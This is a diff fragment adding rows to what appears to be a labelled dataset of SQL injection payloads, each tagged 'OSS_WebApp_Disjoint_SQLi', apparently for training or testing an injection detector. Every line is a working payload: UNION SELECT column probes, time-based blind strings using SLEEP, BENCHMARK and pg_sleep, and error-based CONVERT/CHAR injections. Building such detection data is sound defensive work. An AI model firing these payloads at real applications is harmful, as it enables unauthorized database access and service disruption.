+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17",OSS_WebApp_Disjoint_SQLi
+ORDER BY SLEEP(5)--,OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15--",OSS_WebApp_Disjoint_SQLi
+"AND 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19#",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)+CHAR(113)+CHAR(112)+CHAR(106)+CHAR(107)))--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6--",OSS_WebApp_Disjoint_SQLi
+' GROUP BY columnnames having 1=1 --,OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21--",OSS_WebApp_Disjoint_SQLi
+""" or benchmark(10000000,MD5(1))#",OSS_WebApp_Disjoint_SQLi
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21--",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6#",OSS_WebApp_Disjoint_SQLi
+'LIKE',OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10",OSS_WebApp_Disjoint_SQLi
+or SLEEP(5)=',OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)+CHAR(80)+CHAR(75)+CHAR(116)+CHAR(69)+CHAR(65)))--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT @@VERSION,USER(),SLEEP(5)--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25#",OSS_WebApp_Disjoint_SQLi
+1) or pg_sleep(5)--,OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12#",OSS_WebApp_Disjoint_SQLi
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24--",OSS_WebApp_Disjoint_SQLi
+"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(73)+CHAR(78)+CHAR(74)+CHAR(69)+CHAR(67)+CHAR(84)+CHAR(88)+CHAR(118)+CHAR(120)))--",OSS_WebApp_Disjoint_SQLi
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14#",OSS_WebApp_Disjoint_SQLi
